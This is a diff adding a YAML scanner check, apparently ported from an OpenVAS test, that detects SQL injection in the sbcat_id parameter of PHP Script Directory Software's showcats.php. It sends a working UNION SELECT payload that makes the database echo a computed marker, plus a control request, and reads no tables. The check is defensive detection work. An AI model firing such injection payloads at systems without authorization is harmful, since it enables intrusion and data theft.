@@ -1,0 +1,116 @@
+# PHP Script Directory Software — showcats.php sbcat_id parameter SQL injection
+#
+# The sbcat_id parameter of showcats.php is placed in an SQL query without escaping, so a UNION SELECT with five
+# columns shows its values in the page.
+#
+# Detection (benign real-exploitation proof, QoD 70): under /resources, /script, /phpscript and the web root,
+# index.php must carry the product title ("Script Directory Software - directory software - PHP script directory
+# software"); the feed then requests
+#   showcats.php?sbcat_id=-9999 union all select 2,CONCAT(0x4e4f43544953,A*B),4,6,7 -- 
+# with two random numbers A and B. The page must show NOCTIS followed by A*B, a value computed by the database that
+# appears nowhere in the request, so a page that merely echoes the query cannot match. A control request with
+# sbcat_id=1 must not carry the marker. Read-only: no table is read or written (the original probe reads the admin
+# table).
+#
+# Ported from OpenVAS/Greenbone NVT 2011/gb_php_script_directory_sql_inj_vuln.nasl (GPL-2.0-only).
+# Improvement over the NASL: a computed product instead of a read of the admin table, and a control request.
+uid: 1f14b693-1b45-4ad2-92b7-c475f6f4571b
+name: "PHP Script Directory Software showcats.php sbcat_id parameter SQL injection"
+description: |
+  Tests PHP Script Directory Software for the SQL injection in the sbcat_id parameter of showcats.php.
+
+  Under /resources, /script, /phpscript and the web root, the feed first checks that the home page carries the product
+  title, then requests showcats.php with an sbcat_id that appends a five-column UNION SELECT whose second column is
+  a string built from two random numbers multiplied by the database. The injection is confirmed when the page shows
+  that string, a value that appears nowhere in the request, and a control request with a normal sbcat_id does not.
+  No table is read or written.
+cves: []
+severity: high
+category: sqli
+confidence_base: 0.30
+tags: [php-script-directory, php, sqli, union]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+steps:
+  - id: gen
+    action: script
+    code: |
+      let a = rand_int(1000, 9000);
+      let b = rand_int(1000, 9000);
+      #{ a: a, b: b, sum: (a * b).to_string() }
+    store_as: g
+
+  - id: init-home
+    action: set_var
+    var_name: home
+    var_value: {status: 0, body: ""}
+    loop:
+      over: ["/resources", "/script", "/phpscript", ""]
+      var: adir
+
+  - id: init-probe
+    action: set_var
+    var_name: probe
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctrl
+    action: set_var
+    var_name: ctrl
+    var_value: {status: 0, body: ""}
+
+  - id: home
+    action: http_request
+    method: GET
+    path: "{{adir}}/index.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: home
+
+  - id: probe
+    action: http_request
+    method: GET
+    path: "{{adir}}/showcats.php?sbcat_id=-9999+union+all+select+2,CONCAT(0x4e4f43544953,{{g.a}}*{{g.b}}),4,6,7%20--%20"
+    port: "{{port}}"
+    condition: "home.status == 200 && home.body.contains(\"Script Directory Software - directory software - PHP script directory software\")"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: probe
+
+  - id: control
+    action: http_request
+    method: GET
+    path: "{{adir}}/showcats.php?sbcat_id=1"
+    port: "{{port}}"
+    condition: "home.status == 200 && home.body.contains(\"Script Directory Software - directory software - PHP script directory software\")"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: ctrl
+
+  - id: verdict
+    action: script
+    code: |
+      let pb = if type_of(probe.body) == "string" { probe.body } else { "" };
+      let cb = if type_of(ctrl.body) == "string" { ctrl.body } else { "" };
+      let m = "NOCTIS" + g.sum;
+      #{ ok: home.status == 200 && probe.status == 200 && ctrl.status != 0 && pb.contains(m) && !cb.contains(m) }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "PHP Script Directory Software showcats.php sbcat_id parameter SQL injection"
+        description: "The sbcat_id parameter of showcats.php was placed in an SQL query without escaping: a UNION SELECT whose second column is a string computed by the database from two random numbers was returned in the page, while a request with a normal id did not return it. An attacker can read any table of the application database."
+        remediation: "Cast or escape the sbcat_id parameter (use prepared statements) in showcats.php, or remove the product, as no fixed release is known."
+        confidence_delta: 0.40
+        qod: 70
+        evidence: "{{adir}}/showcats.php?sbcat_id=-9999 union all select 2,CONCAT(0x4e4f43544953,A*B),4,6,7 returned NOCTIS{{g.sum}}; a request with a normal sbcat_id did not"
+      stop: true
